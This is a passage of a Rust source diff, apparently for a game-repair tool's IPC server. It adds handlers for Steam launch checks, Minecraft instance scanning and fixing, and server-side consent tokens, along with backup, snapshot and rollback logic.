+      "games_considered": install.games.len(),
+      "issues": issues,
+    }),
+  )
+}
+
+/// Start a game and watch it, so a fix can be confirmed without asking the user.
+///
+/// This is the only part of the repair path that tests the OUTCOME rather than
+/// the change. Everything else proves a file moved; this proves the game opens.
+///
+/// Deliberately a separate verb: launching a game is disruptive, so it happens
+/// on request and never as a silent step inside `apply_fix`.
+async fn handle_steam_verify_launch(
+  params: Option<&serde_json::Value>,
+  id: serde_json::Value,
+) -> JsonRpcResponse {
+  let Some(app_id) = params
+    .and_then(|p| p.get("app_id"))
+    .and_then(serde_json::Value::as_str)
+  else {
+    return JsonRpcResponse::error(id, INVALID_PARAMS, "app_id is required");
+  };
+
+  // Prefer an explicit hint; otherwise derive one from the detected install
+  // directory, since Steam does not tell us the executable name.
+  let install = crate::steam::scan();
+  let hint = params
+    .and_then(|p| p.get("process_hint"))
+    .and_then(serde_json::Value::as_str)
+    .map(str::to_string)
+    .or_else(|| {
+      install
+        .games
+        .iter()
+        .find(|g| g.app_id == app_id)
+        .and_then(|g| g.install_dir.as_ref())
+        .and_then(|d| d.rsplit(['/', '\\']).next())
+        .map(str::to_string)
+    });
+
+  let Some(hint) = hint else {
+    return JsonRpcResponse::error(
+      id,
+      INVALID_PARAMS,
+      "could not work out which process to watch for; pass process_hint",
+    );
+  };
+
+  let window = params
+    .and_then(|p| p.get("window_seconds"))
+    .and_then(serde_json::Value::as_u64)
+    .unwrap_or(45)
+    .clamp(5, 180);
+
+  match crate::steam::verify::launch_and_observe(app_id, &hint, window).await {
+    Ok(obs) => JsonRpcResponse::success(id, serde_json::to_value(obs).unwrap_or_default()),
+    Err(e) => JsonRpcResponse::error(id, INVALID_PARAMS, e),
+  }
+}
+
+fn handle_minecraft_detect_instances(id: serde_json::Value) -> JsonRpcResponse {
+  use justfixit_minecraft_native::instance_detector::{DetectionResult, InstanceDetector};
+  let detector = InstanceDetector::new();
+  let results = detector.detect_all_extended();
+  let json_results: Vec<serde_json::Value> = results
+    .iter()
+    .map(|result| match result {
+      DetectionResult::JavaEdition(inst) => {
+        serde_json::json!({
+            "type": "java_edition",
+            "path": inst.path.display().to_string(),
+            "launcher": format!("{}", inst.launcher),
+            "name": inst.name,
+            "minecraft_version": inst.minecraft_version,
+            "loader_type": format!("{}", inst.loader_type),
+            "mod_count": inst.mod_count,
+            "has_crash_reports": inst.has_crash_reports,
+        })
+      }
+      DetectionResult::BedrockDetected(bedrock) => {
+        serde_json::json!({
+            "type": "bedrock_detected",
+            "path": bedrock.path.display().to_string(),
+            "message": bedrock.message,
+        })
+      }
+    })
+    .collect();
+  JsonRpcResponse::success(id, serde_json::json!(json_results))
+}
+
+/// Total physical RAM in bytes.
+///
+/// `System::new_all()` refreshes every process, disk, network interface and
+/// component just to read one number — on a busy Mac that is seconds of work,
+/// and it ran on every Minecraft scan. Refresh memory only.
+fn total_memory_bytes() -> u64 {
+  use sysinfo::{MemoryRefreshKind, RefreshKind, System};
+  let sys =
+    System::new_with_specifics(RefreshKind::new().with_memory(MemoryRefreshKind::new().with_ram()));
+  sys.total_memory()
+}
+
+/// First detected Java-edition instance, found on a blocking thread.
+/// First detected Java-edition instance (blocking; see `first_java_instance_path`).
+fn detect_minecraft_instance() -> Option<String> {
+  use justfixit_minecraft_native::instance_detector::InstanceDetector;
+  InstanceDetector::new()
+    .detect_all()
+    .first()
+    .map(|inst| inst.path.display().to_string())
+}
+
+async fn first_java_instance_path() -> Option<String> {
+  use justfixit_minecraft_native::instance_detector::InstanceDetector;
+  tokio::task::spawn_blocking(|| {
+    InstanceDetector::new()
+      .detect_all()
+      .first()
+      .map(|inst| inst.path.display().to_string())
+  })
+  .await
+  .ok()
+  .flatten()
+}
+
+/// Structured `.jfx` packages in the synced catalog cache, newest version per
+/// `package_id`, as raw JSON. Nothing here is trusted yet: every candidate is
+/// signature-checked again before it can replace an embedded package.
+fn load_catalog_package_overrides(
+  cache_dir: &std::path::Path,
+) -> justfixit_minecraft_native::repair::PackageOverrides {
+  use justfixit_minecraft_native::repair::version_newer;
+  const MAX_PACKAGE_BYTES: u64 = 1024 * 1024;
+
+  fn walk(dir: &std::path::Path, depth: usize, out: &mut Vec<std::path::PathBuf>) {
+    if depth > 4 {
+      return;
+    }
+    let Ok(entries) = std::fs::read_dir(dir) else {
+      return;
+    };
+    for entry in entries.flatten() {
+      let path = entry.path();
+      if path.is_dir() {
+        walk(&path, depth + 1, out);
+      } else if path.extension().is_some_and(|e| e == "jfx") {
+        out.push(path);
+      }
+    }
+  }
+
+  let mut files = Vec::new();
+  for tier in ["vendor", "community", "experimental"] {
+    walk(&cache_dir.join(tier), 0, &mut files);
+  }
+
+  let mut best: std::collections::HashMap<String, (String, String)> = Default::default();
+  for path in files {
+    if std::fs::metadata(&path)
+      .map(|m| m.len())
+      .unwrap_or(u64::MAX)
+      > MAX_PACKAGE_BYTES
+    {
+      continue;
+    }
+    let Ok(src) = std::fs::read_to_string(&path) else {
+      continue;
+    };
+    let Ok(v) = serde_json::from_str::<serde_json::Value>(&src) else {
+      continue;
+    };
+    let (Some(id), Some(ver)) = (
+      v.get("package_id").and_then(|x| x.as_str()),
+      v.get("version").and_then(|x| x.as_str()),
+    ) else {
+      continue;
+    };
+    let newer = best.get(id).is_none_or(|(cur, _)| version_newer(ver, cur));
+    if newer {
+      best.insert(id.to_string(), (ver.to_string(), src));
+    }
+  }
+  best.into_iter().map(|(id, (_, src))| (id, src)).collect()
+}
+
+/// Server-side bound on a Minecraft scan. It sits below the desktop's 60 s
+/// client budget so the person gets this specific answer instead of a generic
+/// timeout. (The blocking task cannot be cancelled; it finishes on its own.)
+const MINECRAFT_SCAN_BUDGET: std::time::Duration = std::time::Duration::from_secs(45);
+
+/// Scan a Minecraft instance for issues and return them in a problem-list
+/// shape the Tauri UI can render directly.
+///
+/// RC audit P0-1 (scanner-side). The generic agent scanner has no
+/// `ScanCategory::Minecraft` arm, so `minecraft_scan` / `minecraft_check_*`
+/// previously fell through to `ScanCategory::All` — generic system noise
+/// labelled "minecraft" in the UI. This handler delegates directly to
+/// `MinecraftDiagnostics::diagnose` (the same path the CLI binary uses)
+/// and maps `DiagnosticIssue` → UI `{id, title, description, severity,
+/// category}` fields. Severity maps to a 0-100 score so the existing
+/// `severityColor()` JS helper in Minecraft.svelte keeps working.
+///
+/// Params (all optional): `{ "instance_path"?: string }`. Auto-detects
+/// the first Java-edition instance if omitted.
+async fn handle_minecraft_scan_issues(
+  params: Option<&serde_json::Value>,
+  id: serde_json::Value,
+) -> JsonRpcResponse {
+  use justfixit_minecraft_core::IssueSeverity;
+  use justfixit_minecraft_native::{NativeArchiveReader, NativeFileSystem};
+
+  let explicit_path = params
+    .and_then(|p| p.get("instance_path"))
+    .and_then(|v| v.as_str())
+    .map(String::from);
+
+  let instance_path: String = if let Some(p) = explicit_path {
+    p
+  } else {
+    match first_java_instance_path().await {
+      Some(path) => path,
+      None => {
+        // No instance detected = no issues. The UI handles the empty case
+        // ("Your Minecraft looks great!"); we don't treat absence as error.
+        return JsonRpcResponse::success(
+          id,
+          serde_json::json!({
+              "instance_path": null,
+              "problems": [],
+              "issues_total": 0,
+              "issues_critical": 0,
+              "issues_warning": 0,
+              "issues_info": 0,
+          }),
+        );
+      }
+    }
+  };
+
+  let diag_path = instance_path.clone();
+  let diagnose_task = tokio::task::spawn_blocking(move || {
+    use justfixit_minecraft_core::orchestrator::MinecraftDiagnostics;
+    let fs = NativeFileSystem;
+    let ar = NativeArchiveReader;
+    let system_ram = total_memory_bytes();
+    MinecraftDiagnostics::diagnose(&diag_path, system_ram, &fs, &ar)
+  });
+  let diagnose_result = match tokio::time::timeout(MINECRAFT_SCAN_BUDGET, diagnose_task).await {
+    Ok(joined) => joined,
+    Err(_) => {
+      warn!(instance_path = %instance_path, "minecraft scan exceeded its budget");
+      return JsonRpcResponse::error(
+        id,
+        INTERNAL_ERROR,
+        format!(
+          "timed out: checking Minecraft took longer than {}s",
+          MINECRAFT_SCAN_BUDGET.as_secs()
+        ),
+      );
+    }
+  };
+
+  let report = match diagnose_result {
+    Ok(r) => r,
+    Err(e) => {
+      return JsonRpcResponse::error(
+        id,
+        INTERNAL_ERROR,
+        format!("minecraft scan task failed: {e}"),
+      );
+    }
+  };
+
+  // Map DiagnosticIssue → UI problem shape.
+  // The UI expects: { id, title, description, severity (0-100), category }.
+  let problems: Vec<serde_json::Value> = report
+    .issues
+    .iter()
+    .enumerate()
+    .map(|(idx, issue)| {
+      let category_slug = format!("{:?}", issue.category)
+        .chars()
+        .flat_map(|c| {
+          if c.is_uppercase() {
+            vec!['_', c.to_ascii_lowercase()]
+          } else {
+            vec![c]
+          }
+        })
+        .collect::<String>()
+        .trim_start_matches('_')
+        .to_string();
+      let title = match issue.category {
+        justfixit_minecraft_core::IssueCategory::OutOfMemory => "Out of memory",
+        justfixit_minecraft_core::IssueCategory::MissingDependency => "Missing mod dependency",
+        justfixit_minecraft_core::IssueCategory::LoaderMismatch => "Loader mismatch",
+        justfixit_minecraft_core::IssueCategory::MixinConflict => "Mixin conflict",
+        justfixit_minecraft_core::IssueCategory::JavaVersion => "Java version mismatch",
+        justfixit_minecraft_core::IssueCategory::ModConflict => "Mod conflict",
+        justfixit_minecraft_core::IssueCategory::VersionIncompatibility => {
+          "Mod version incompatible"
+        }
+        justfixit_minecraft_core::IssueCategory::CrashDetected => "Crash detected",
+        _ => "Minecraft issue",
+      };
+      let severity_score: u8 = match issue.severity {
+        IssueSeverity::Critical => 90,
+        IssueSeverity::Warning => 55,
+        IssueSeverity::Info => 15,
+      };
+      serde_json::json!({
+          "id": format!("minecraft-{category_slug}-{idx}"),
+          "title": title,
+          "description": issue.description,
+          "severity": severity_score,
+          "category": category_slug,
+          "affected_mods": issue.affected_mods,
+      })
+    })
+    .collect();
+
+  let critical = report
+    .issues
+    .iter()
+    .filter(|i| matches!(i.severity, IssueSeverity::Critical))
+    .count();
+  let warning = report
+    .issues
+    .iter()
+    .filter(|i| matches!(i.severity, IssueSeverity::Warning))
+    .count();
+  let info = report
+    .issues
+    .iter()
+    .filter(|i| matches!(i.severity, IssueSeverity::Info))
+    .count();
+
+  JsonRpcResponse::success(
+    id,
+    serde_json::json!({
+        "instance_path": instance_path,
+        "problems": problems,
+        "issues_total": report.issues.len(),
+        "issues_critical": critical,
+        "issues_warning": warning,
+        "issues_info": info,
+    }),
+  )
+}
+
+/// Mint a single-use Minecraft consent token and store it server-side.
+///
+/// SEC-CRIT-1: this is the first half of the two-step Minecraft fix gate.
+/// The Tauri command calls this IPC before calling `minecraft_apply_fix`.
+/// The handler mints a cryptographically random token, stores it in
+/// `AI_CONSENT_TOKENS` under `MINECRAFT_CONSENT_KEY` (replacing any prior
+/// un-consumed slot), and returns the token to the caller.
+///
+/// `minecraft_apply_fix` then looks up and CONSUMES that stored token and
+/// compares it (constant-time) against the caller-supplied value. Because
+/// `expected` comes from server state and the slot is consumed on use,
+/// a replayed or caller-forged token is always refused.
+/// Mint a server-side single-use consent token for a `discover_and_fix` call.
+///
+/// Params: `{ "problem_id": str }` — required. The token is keyed by `problem_id`
+/// and stored in `AI_CONSENT_TOKENS`. `handle_discover_and_fix` consumes it
+/// (single-use, constant-time) — the caller never mints or stores a token.
+/// Mirrors the `propose_fix` + `handle_request_minecraft_consent` pattern
+/// (29-05 server-side-consent invariant, T-32-10/T-32-11).
+fn handle_request_discover_consent(
+  params: Option<&serde_json::Value>,
+  id: serde_json::Value,
+) -> JsonRpcResponse {
+  let problem_id = match params
+    .and_then(|p| p.get("problem_id"))
+    .and_then(|v| v.as_str())
+  {
+    Some(pid) if !pid.is_empty() => pid.to_string(),
+    _ => {
+      return JsonRpcResponse::error(id, INVALID_PARAMS, "problem_id is required");
+    }
+  };
+
+  if problem_id.starts_with(RESERVED_CONSENT_KEY_PREFIX) {
+    warn!(
+      problem_id = %problem_id,
+      "rejected discover consent request: problem_id uses reserved internal namespace"
+    );
+    return JsonRpcResponse::error(
+      id,
+      INVALID_PARAMS,
+      "problem_id must not start with the reserved '__' namespace prefix",
+    );
+  }
+
+  let token = generate_consent_token();
+  match AI_CONSENT_TOKENS.lock() {
+    Ok(mut map) => {
+      map.insert(problem_id.clone(), token.clone());
+      info!(problem_id = %problem_id, "discover consent token minted and stored server-side");
+      JsonRpcResponse::success(id, serde_json::json!({ "consent_token": token }))
+    }
+    Err(e) => {
+      error!(error = %e, "consent token store lock poisoned");
+      JsonRpcResponse::error(id, INTERNAL_ERROR, "consent token store unavailable")
+    }
+  }
+}
+
+fn handle_request_minecraft_consent(id: serde_json::Value) -> JsonRpcResponse {
+  // generate_consent_token() is CSPRNG-only (no clock fallback) — see fn def.
+  let token = generate_consent_token();
+  match AI_CONSENT_TOKENS.lock() {
+    Ok(mut map) => {
+      map.insert(MINECRAFT_CONSENT_KEY.to_string(), token.clone());
+      info!("minecraft consent token minted and stored server-side");
+      JsonRpcResponse::success(id, serde_json::json!({ "consent_token": token }))
+    }
+    Err(e) => {
+      error!(error = %e, "consent token store lock poisoned");
+      JsonRpcResponse::error(id, INTERNAL_ERROR, "consent token store unavailable")
+    }
+  }
+}
+
+/// Mint a server-side single-use consent token for a `rollback_fix` call
+/// (pick-list #7).
+///
+/// Params: `{ "snapshot_name": str, "changed_paths"?: [str] }`. The token is
+/// CSPRNG-generated server-side and stored under a key bound to the exact
+/// rollback target (snapshot name + path-set digest), so it can never be
+/// replayed against a different snapshot or path set. `handle_rollback_fix`
+/// looks it up, consumes it, and compares constant-time. Mirrors the
+/// `handle_request_discover_consent` / `handle_request_minecraft_consent`
+/// server-side-consent pattern (29-05 invariant).
+fn handle_request_rollback_consent(
+  params: Option<&serde_json::Value>,
+  id: serde_json::Value,
+) -> JsonRpcResponse {
+  let snapshot_name = match params
+    .and_then(|p| p.get("snapshot_name"))
+    .and_then(|v| v.as_str())
+  {
+    Some(s) if !s.is_empty() => s.to_string(),
+    _ => return JsonRpcResponse::error(id, INVALID_PARAMS, "snapshot_name is required"),
+  };
+  let changed_paths: Vec<String> = params
+    .and_then(|p| p.get("changed_paths"))
+    .and_then(|v| v.as_array())
+    .map(|arr| {
+      arr
+        .iter()
+        .filter_map(|v| v.as_str().map(String::from))
+        .collect()
+    })
+    .unwrap_or_default();
+
+  let token = generate_consent_token();
+  match AI_CONSENT_TOKENS.lock() {
+    Ok(mut map) => {
+      map.insert(
+        rollback_consent_key(&snapshot_name, &changed_paths),
+        token.clone(),
+      );
+      info!(snapshot_name = %snapshot_name, "rollback consent token minted and stored server-side");
+      JsonRpcResponse::success(id, serde_json::json!({ "consent_token": token }))
+    }
+    Err(e) => {
+      error!(error = %e, "consent token store lock poisoned");
+      JsonRpcResponse::error(id, INTERNAL_ERROR, "consent token store unavailable")
+    }
+  }
+}
+
+/// Apply JFX-package fixes to a Minecraft instance, library-style.
+///
+/// Safety gates (T-29-13, T-29-14, T-29-15 / 29-05-PLAN.md Option A):
+///   - Kill-switch check (T-29-14): an engaged kill switch aborts before any side effect.
+///   - Consent-token check (T-29-13 / SEC-CRIT-1): the caller must first call
+///     `request_minecraft_consent`, which mints a CSPRNG token and stores it server-side.
+///     `minecraft_apply_fix` looks up + CONSUMES that stored token and compares it
+///     (constant-time) against the supplied value. `expected` comes from server state,
+///     never from the caller — a replayed or forged token is always refused.
+///   - Abort on snapshot failure (T-29-15): in non-dry-run, a failed pre-flight snapshot is
+///     a hard abort rather than warn+proceed — we need a rollback net before writing files.
+///   - Auto-rollback on fix failure (T-29-15): when `outcome.rollback_required` (a package
+///     failed after it began writing; ADR 0001 §4a) and a snapshot
+///     exists, the instance directory is automatically restored from the snapshot.
+///
+/// RC audit P0-1 (docs/audits/2026-05-28-RC-READINESS.md). The previous
+/// `minecraft_fix` Tauri command routed through the legacy `execute_fix`
+/// helper (since removed in FIX-H), which had no `minecraft-*` branch and
+/// silently returned "no fix available." This handler instead:
+///
+///   1. Checks safety gates (kill switch + consent) before any side effect.
+///   2. Detects (or accepts) the Minecraft instance path.
+///   3. Runs `MinecraftDiagnostics::diagnose` to gather issues.
+///   4. Creates a mandatory pre-flight APFS snapshot (aborts on failure in non-dry-run).
+///   5. Calls `minecraft_native::repair::apply_fixes` which runs each JFX
+///      package through `JfxExecutor` + the `MinecraftRepairOps` native
+///      handler. Signatures are Ed25519-verified inside that path (P0-2);
+///      no env key → fail-closed.
+///   6. On failure, auto-rolls back to the pre-flight snapshot.
+///   7. Returns the structured `RepairOutcome` + the snapshot id + rolled_back flag.
+///
+/// Params: `{ "consent_token": string, "instance_path"?: string, "dry_run"?: bool,
+///            "skip_deps"?: bool }`
+/// `consent_token` is required. `instance_path` defaults to the first detected
+/// Java-edition instance.
+async fn handle_minecraft_apply_fix(
+  params: Option<&serde_json::Value>,
+  id: serde_json::Value,
+) -> JsonRpcResponse {
+  use justfixit_minecraft_native::{NativeArchiveReader, NativeFileSystem};
+
+  // ── Safety gates: kill switch + consent (BEFORE any side effect) ─────
+  // Mirror the discover_and_fix gate construction (ipc_server.rs:1268).
+  // ConsentGate::token(expected, provided) validates via constant-time eq;
+  // an empty token or mismatch returns ConsentInvalid immediately.
+  let consent_token = match params
+    .and_then(|p| p.get("consent_token"))
+    .and_then(|v| v.as_str())
+  {
+    Some(t) if !t.is_empty() => t.to_string(),
+    _ => {
+      return JsonRpcResponse::error(
+        id,
+        INVALID_PARAMS,
+        "consent_token is required for minecraft_apply_fix",
+      );
+    }
+  };
+
+  // SEC-CRIT-1: look up and CONSUME the server-minted token. The expected
+  // value comes from server state (AI_CONSENT_TOKENS), never from the caller.
+  // Constant-time comparison prevents timing side-channels; removal-on-use
+  // makes replay impossible. Absent/expired slot → reject.
+  let expected_token = match AI_CONSENT_TOKENS.lock() {
+    Ok(mut map) => {
+      debug!(
+        map_size = map.len(),
+        "checking minecraft consent token store"
+      );
+      match map.remove(MINECRAFT_CONSENT_KEY) {
+        Some(t) => t,
+        None => {
+          warn!(
+            "minecraft_apply_fix: no pending consent token — call request_minecraft_consent first"
+          );
+          return JsonRpcResponse::error(
+            id,
+            INVALID_PARAMS,
+            "no pending minecraft consent token; call request_minecraft_consent first",
+          );
+        }
+      }
+    }
+    Err(e) => {
+      error!(error = %e, "consent token store lock poisoned");
+      return JsonRpcResponse::error(id, INTERNAL_ERROR, "consent token store unavailable");
+    }
+  };
+
+  {
+    use subtle::ConstantTimeEq;
+    let ok: bool = expected_token
+      .as_bytes()
+      .ct_eq(consent_token.as_bytes())
+      .into();
+    if !ok {
+      warn!("minecraft_apply_fix: consent token mismatch");
+      return JsonRpcResponse::error(id, INVALID_PARAMS, "invalid or expired consent token");
+    }
+  }
+
+  let Some(home) = dirs::home_dir() else {
+    return JsonRpcResponse::error(id, INTERNAL_ERROR, "could not resolve home directory");
+  };
+  let base_dir = home.join(".justfixit");
+
+  // Kill-switch check. Consent is already validated above; pass NotRequired
+  // into ExecutionGates so we don't re-validate with a now-consumed token.
+  let gates = crate::agent::executor::ExecutionGates::new(
+    Some(crate::safety::kill_switch::KillSwitch::new(&base_dir)),
+    crate::agent::executor::ConsentGate::NotRequired,
+  );
+
+  if let Err(e) = gates.check() {
+    warn!(error = %e, "minecraft_apply_fix refused by kill-switch gate");
+    return JsonRpcResponse::error(id, INVALID_PARAMS, e.to_string());
+  }
+  debug!("minecraft_apply_fix: safety gates passed (kill switch + server-side consent)");
+
+  // ── Resolve target Minecraft instance ────────────────────────────────
+  let explicit_path = params
+    .and_then(|p| p.get("instance_path"))
+    .and_then(|v| v.as_str())
+    .map(String::from);
+
+  let instance_path: String = if let Some(p) = explicit_path {
+    p
+  } else {
+    match first_java_instance_path().await {
+      Some(path) => path,
+      None => {
+        return JsonRpcResponse::error(
+          id,
+          INVALID_PARAMS,
+          "no Minecraft instance found and none provided; pass instance_path",
+        );
+      }
+    }
+  };
+
+  let dry_run = params
+    .and_then(|p| p.get("dry_run"))
+    .and_then(|v| v.as_bool())
+    .unwrap_or(false);
+
+  let skip_deps = params
+    .and_then(|p| p.get("skip_deps"))
+    .and_then(|v| v.as_bool())
+    .unwrap_or(false);
+
+  info!(instance_path = %instance_path, dry_run, skip_deps, "minecraft_apply_fix starting");
+
+  // ── Diagnose (synchronous; runs in a blocking task because mod scanning
+  //    walks the filesystem) ─────────────────────────────────────────────
+  let diag_path = instance_path.clone();
+  let diagnose_result = tokio::task::spawn_blocking(move || {
+    use justfixit_minecraft_core::orchestrator::MinecraftDiagnostics;
+    let fs = NativeFileSystem;
+    let ar = NativeArchiveReader;
+    let system_ram = total_memory_bytes();
+    let report = MinecraftDiagnostics::diagnose(&diag_path, system_ram, &fs, &ar);
+    (report, system_ram)
+  })
+  .await;
+
+  let (report, system_ram) = match diagnose_result {
+    Ok(t) => t,
+    Err(e) => {
+      return JsonRpcResponse::error(
+        id,
+        INTERNAL_ERROR,
+        format!("minecraft diagnostic task failed: {e}"),
+      );
+    }
+  };
+
+  if report.issues.is_empty() {
+    info!(instance_path = %instance_path, "minecraft_apply_fix: no issues to fix");
+    return JsonRpcResponse::success(
+      id,
+      serde_json::json!({
+          "status": "no_issues",
+          "instance_path": instance_path,
+          "issues_found": 0,
+      }),
+    );
+  }
+
+  let issues_found = report.issues.len();
+  info!(instance_path = %instance_path, issues_found, "minecraft_apply_fix: issues detected");
+
+  let MinecraftRepairRun {
+    outcome,
+    undo_handle,
+    system_snapshot: snapshot_id_str,
+    backup_dir,
+    rolled_back,
+  } = match run_minecraft_repair(
+    &instance_path,
+    &report,
+    system_ram,
+    issues_found,
+    dry_run,
+    skip_deps,
+  )
+  .await
+  {
+    Ok(run) => run,
+    Err(message) => return JsonRpcResponse::error(id, INTERNAL_ERROR, message),
+  };
+  let all_succeeded = outcome.all_succeeded();
+
+  let outcome_json = serde_json::to_value(&outcome).unwrap_or(serde_json::Value::Null);
+
+  JsonRpcResponse::success(
+    id,
+    serde_json::json!({
+        "status": if all_succeeded { "success" } else if rolled_back { "rolled_back" } else if outcome.fixed_nothing() { "nothing_fixed" } else { "partial_failure" },
+        "instance_path": instance_path,
+        "issues_found": issues_found,
+        "outcome": outcome_json,
+        // Undo handle for rollback_fix (see "Manual Undo record" above).
+        "snapshot_name": undo_handle,
+        "system_snapshot": snapshot_id_str,
+        "backup_dir": backup_dir,
+        "rolled_back": rolled_back,
+    }),
+  )
+}
+
+/// What one run of the built-in Minecraft repair did.
+struct MinecraftRepairRun {
+  outcome: justfixit_minecraft_native::repair::RepairOutcome,
+  /// Handle for `rollback_fix` (system snapshot id, else `jfx-backup-<session>`).
+  undo_handle: Option<String>,
+  system_snapshot: Option<String>,
+  backup_dir: Option<String>,
+  rolled_back: bool,
+}
+
+/// Run the built-in Minecraft repair on `instance_path` for an already-made
+/// `report`: instance backup (the rollback net — refused if it can't be
+/// taken), optional platform snapshot, apply, auto-rollback on failure,
+/// manual-Undo registration and the outcome record. Callers have already
+/// passed the consent and kill-switch gates. Shared by `minecraft_apply_fix`
+/// (Minecraft page) and the problem-card Fix It path ([`FixPlan::Minecraft`]).
+async fn run_minecraft_repair(
+  instance_path: &str,
+  report: &justfixit_minecraft_core::DiagnosticReport,
+  system_ram: u64,
+  issues_found: usize,
+  dry_run: bool,
+  skip_deps: bool,
+) -> Result<MinecraftRepairRun, String> {
+  use justfixit_minecraft_native::NativeFileSystem;
+
+  // ── Pre-flight snapshot ──────────────────────────────────────────────
+  // In non-dry-run mode, failure ABORTS the fix (T-29-15). We must not write
+  // files without a rollback net — unlike the old policy of warn+proceed.
+  // dry_run skips the snapshot (no files written).
+  // T-29-15 says never write without a rollback net. It did NOT have to mean a
+  // whole-volume snapshot, and on Windows that distinction is the difference
+  // between a working product and none: the Windows implementation shells
+  // `vssadmin create shadow`, which needs administrator elevation AND is a
+  // Windows Server verb — the elevated VSS test that passes in CI runs on
+  // `windows-latest`, which is Server. On the Windows 11 machine an actual
+  // customer owns, that call fails, and this function used to abort every
+  // Minecraft fix before touching a file.
+  //
+  // A Minecraft fix is scoped to one instance directory, so the net is too: a
+  // recursive copy of that instance, which needs no elevation and exists on
+  // every platform. `backup_tree` REFUSES rather than partially covering, so a
+  // net we report is a net we have. The platform snapshot is still taken when
+  // it works, and still preferred for rollback — it is now a bonus rather than
+  // a precondition.
+  let backup = if dry_run {
+    None
+  } else {
+    let path = instance_path.to_string();
+    let built = tokio::task::spawn_blocking(move || {
+      let fs = NativeFileSystem;
+      let mut b = justfixit_minecraft_core::file_backup::FileBackup::new(&path, &fs)?;
+      b.backup_tree(&path, &fs, MINECRAFT_BACKUP_MAX_BYTES)?;
+      Ok::<_, String>(b)
+    })
+    .await;
+
+    match built {
+      Ok(Ok(b)) => {
+        info!(
+          backup_dir = %b.backup_dir(),
+          files = b.backed_up_files().len(),
+          "pre-flight instance backup created"
+        );
+        Some(b)
+      }
+      Ok(Err(e)) => {
+        warn!(error = %e, "pre-flight instance backup failed; aborting Minecraft fix for safety");
+        return Err(format!(
+          "could not back up the Minecraft instance, so the fix was not run — \
+           there would have been no way to undo it. Use dry_run=true to preview \
+           the fix instead. Details: {e}"
+        ));
+      }
+      Err(e) => {
+        return Err(format!("instance backup task failed: {e}"));
+      }
+    }
+  };
+
+  let snapshot_handle = if dry_run {
+    None
+  } else if crate::fix::file_undo::system_snapshots_disabled() {
+    // Test switch (fix/file_undo.rs): the instance backup above is the net.
+    warn!(
+      "{} is set: skipping the system snapshot; undo will use the instance backup",
+      crate::fix::file_undo::DISABLE_SYSTEM_SNAPSHOT_ENV
+    );
+    None
+  } else {
+    match crate::agent::snapshot::create_snapshot(&format!("minecraft_apply_fix: {instance_path}"))
+      .await
+    {
+      Ok(h) => {
+        info!(snapshot_id = %h.info.platform_id, "pre-flight snapshot created");
+        Some(h)
+      }
+      Err(e) => {
+        // No longer fatal — the instance backup above is the net.
+        info!(
+          error = %e,
+          "platform snapshot unavailable; proceeding on the instance backup alone"
+        );
+        None
+      }
+    }
+  };
+
+  // ── Apply fixes ──────────────────────────────────────────────────────
+  // Newer signed copies of the selected packages from the synced catalog
+  // replace the embedded ones (re-verified inside apply; see
+  // repair::apply_fixes_with_overrides).
+  let overrides = tokio::task::spawn_blocking(|| {
+    dirs::home_dir()
+      .map(|h| load_catalog_package_overrides(&h.join(".justfixit").join("cache")))
+      .unwrap_or_default()
+  })
+  .await
+  .unwrap_or_default();
+  let outcome = justfixit_minecraft_native::repair::apply_fixes_with_overrides(
+    report,
+    instance_path,
+    system_ram,
+    dry_run,
+    skip_deps,
+    &overrides,
+  )
+  .await;
+
+  // ── Outcome handling + auto-rollback on failure ──────────────────────
+  let all_succeeded = outcome.all_succeeded();
+  let snapshot_id_str = snapshot_handle.as_ref().map(|h| h.info.platform_id.clone());
+
+  // Auto-rollback (T-29-15): when fixes fail and a snapshot exists, restore
+  // the instance to its pre-fix state. This matches execute_package_gated's
+  // semantics. changed_paths is the instance root (full-instance restore).
+  // Only a package that failed after it began changing the instance warrants
+  // the full-instance restore (ADR 0001 §4a). A fix that failed its
+  // pre-flight, signature or validation checks changed nothing, so rolling
+  // back would only undo the independent fixes that did apply (QA 0.1.3: the
+  // JVM tuner and loader-mismatch fixes were lost to an unrelated missing-
+  // dependency pre-flight error).
+  let mut rolled_back = false;
+  if outcome.rollback_required {
+    // Prefer the platform snapshot where one exists — it captures state the
+    // instance copy cannot. Fall back to the scoped backup, which is the only
+    // net present on a non-elevated Windows machine.
+    if let Some(ref handle) = snapshot_handle {
+      info!(
+        snapshot_id = %handle.info.platform_id,
+        packages_failed = outcome.packages_failed,
+        "minecraft fix failures detected; auto-rolling back to pre-flight snapshot"
+      );
+      match crate::agent::snapshot::rollback(handle, &outcome.changed_paths).await {
+        Ok(()) => {
+          rolled_back = true;
+          info!(snapshot_id = %handle.info.platform_id, "auto-rollback complete");
+        }
+        Err(e) => {
+          error!(
+            error = %e,
+            snapshot_id = %handle.info.platform_id,
+            "snapshot auto-rollback failed; falling back to the instance backup"
+          );
+        }
+      }
+    }
+
+    if !rolled_back {
+      if let Some(ref b) = backup {
+        // Same restore-and-clean as manual Undo (fix/file_undo.rs): put the
+        // tree back as it was, removing what the fix added, and keep the
+        // `.justfixit-backups` session as restore history.
+        let restored = tokio::task::block_in_place(|| crate::fix::file_undo::restore_and_clean(b))
+          .map(|r| {
+            (
+              r.files_restored,
+              r.artifacts_removed,
+              r.cleanup_failures.len(),
+            )
+          });
+        match restored {
+          Ok((n, removed, cleanup_failures)) => {
+            rolled_back = true;
+            info!(
+              files_restored = n,
+              artifacts_removed = removed,
+              cleanup_failures,
+              packages_failed = outcome.packages_failed,
+              "minecraft fix failures detected; instance restored from pre-flight backup"
+            );
+          }
+          Err(e) => {
+            // Leave the backup on disk — it is the user's manual recovery path.
+            error!(
+              error = %e,
+              backup_dir = %b.backup_dir(),
+              "instance restore failed; backup left in place for manual recovery"
+            );
+          }
+        }
+      }
+    }
+  } else if let Some(ref handle) = snapshot_handle {
+    debug!(snapshot_id = %handle.info.platform_id, "leaving snapshot in place for user recovery window");
+  }
+
+  // ── Manual Undo record ───────────────────────────────────────────────
+  // Whatever changed stays undoable by `rollback_fix`, with or without a
+  // system snapshot: register the instance backup and return the handle as
+  // `snapshot_name` (the platform ID when there is one, else jfx-backup-<session>).
+  // Before 0.1.3 Undo knew only the snapshot, which a normal macOS user can't
+  // mount and non-admin Windows never has (CI QA pipeline 2909545589).
+  let mut undo_handle = snapshot_id_str.clone();
+  if !rolled_back {
+    if let (Some(b), Some(home)) = (backup.as_ref(), dirs::home_dir()) {
+      let base = home.join(".justfixit");
+      match tokio::task::block_in_place(|| {
+        crate::fix::file_undo::register(&base, b, snapshot_id_str.as_deref())
+      }) {
+        Ok(h) => undo_handle = Some(h),
+        Err(e) => {
